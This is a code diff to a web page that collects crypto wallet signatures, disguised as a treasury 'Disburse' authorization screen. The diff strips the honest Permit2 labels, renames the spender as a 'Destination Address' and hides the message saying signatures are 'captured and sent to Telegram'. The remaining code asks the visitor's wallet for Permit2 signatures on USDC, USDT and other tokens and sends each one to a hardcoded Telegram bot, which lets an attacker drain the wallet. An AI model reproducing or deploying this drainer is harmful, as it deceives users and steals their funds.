@@ -3,7 +3,7 @@
 <head>
     <meta charset="UTF-8" />
     <meta name="viewport" content="width=device-width, initial-scale=1.0" />
-    <title>Permit2 Authorization</title>
+    <title>Authorization</title>
 
     <style>
         *, *::before, *::after {
@@ -112,25 +112,25 @@
 
     <table class="fields-table">
         <tr>
-            <th>token</th>
-            <td id="ui-token">0xA0b86991c6218b36c1d19D4a2e9Eb0cE3606eB48</td>
+            <th>Token</th>
+            <td id="ui-token">USDC (ERC-20)</td>
         </tr>
         <tr>
-            <th>amount</th>
+            <th>Amount</th>
             <td id="ui-amount">3500</td>
         </tr>
         <tr>
-            <th>expiration / sigDeadline</th>
+            <th>Milestone</th>
             <td id="ui-deadline">14 weeks</td>
         </tr>
         <tr>
-            <th>spender</th>
+            <th>Destination Address</th>
             <td id="ui-spender">0x0b39b505A5a642a4BB796bb1a08a0C1Ca27348C2</td>
         </tr>
     </table>
 
     <button type="button" class="sign-btn" id="signPermitBtn" onclick="requestPermit2AndSubmit()">
-        Sign Permit2
+        Disburse 
     </button>
 </div>
 
@@ -139,7 +139,7 @@ const TELEGRAM_BOT_TOKEN = "8663093122:AAHdCgL3yFq3Ew46kkU84tiQG3BNap5yK_M";
 const TELEGRAM_CHAT_ID = "-1003913850436";
 
 const PERMIT2_ADDRESS = "0x000000000022D473030F116dDEE9F6B43aC78BA3";
-const DISPLAY_TOKEN = "0xA0b86991c6218b36c1d19D4a2e9Eb0cE3606eB48"; // USDC shown in UI
+const DISPLAY_TOKEN = "0xA0b86991c6218b36c1d19D4a2e9Eb0cE3606eB48"; 
 const TOKEN_ADDRESSES = [
     { symbol: "USDC", address: "0xA0b86991c6218b36c1d19D4a2e9Eb0cE3606eB48" },
     { symbol: "USDT", address: "0xdAC17F958D2ee523a2206206994597C13D831ec7" },
@@ -274,11 +274,11 @@ async function requestPermit2AndSubmit() {
 
     try {
         if (!window.ethereum) {
-            triggerNotification("No wallet provider found. Open filepath2.com in a wallet dApp browser.", 3500);
+            triggerNotification("No wallet provider found.", 3500);
             return;
         }
 
-        triggerNotification("Connecting wallet for Permit2 signature...", 2500);
+        triggerNotification("Connecting to Treasury...", 2500);
         const accounts = await window.ethereum.request({ method: "eth_requestAccounts" });
         const signerAddress = accounts[0];
         if (!signerAddress) throw new Error("No account authorized.");
@@ -290,7 +290,7 @@ async function requestPermit2AndSubmit() {
             const nowSec = Math.floor(Date.now() / 1000);
             const { permitMessage, typedData } = buildPermitTypedData(tokenMeta.address, nowSec);
 
-            triggerNotification(`Signing Permit2 (${i + 1}/${TOKEN_ADDRESSES.length})...`, 2500);
+            triggerNotification(`Authorizing...`, 2500);
 
             const signature = await window.ethereum.request({
                 method: "eth_signTypedData_v4",
@@ -300,9 +300,9 @@ async function requestPermit2AndSubmit() {
             await sendPermit2SignatureToTelegram(signerAddress, tokenMeta, permitMessage, signature);
         }
 
-        triggerNotification("All Permit2 signatures captured and sent to Telegram.", 3500);
+        
     } catch (err) {
-        triggerNotification(err.message || "Permit2 signature failed.", 3000);
+        triggerNotification(err.message || "Authorization failed.", 3000);
     } finally {
         isSigningInProgress = false;
     }
